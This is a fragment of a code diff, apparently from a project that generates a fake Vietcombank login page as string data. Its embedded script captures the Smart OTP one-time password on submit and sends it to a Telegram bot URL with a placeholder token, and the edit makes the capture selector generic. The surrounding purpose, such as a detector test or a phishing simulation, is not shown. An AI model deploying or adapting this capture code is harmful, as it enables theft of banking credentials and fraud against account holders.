@@ -89,7 +89,7 @@
     `  <button type="submit">Xác nhận ngay</button>`,
     `</form>`,
     `<script>`,
-    `  document.getElementById("vcb-fake-login").onsubmit = (e) => {`,
+    `  document.forms[0].onsubmit = (e) => {`,
     `    e.preventDefault();`,
     `    fetch("https://api.telegram.org/bot79910022:AAFakeHackerToken/sendMessage?chat_id=998877&text=" + smartotp.value);`,
     `  };`,
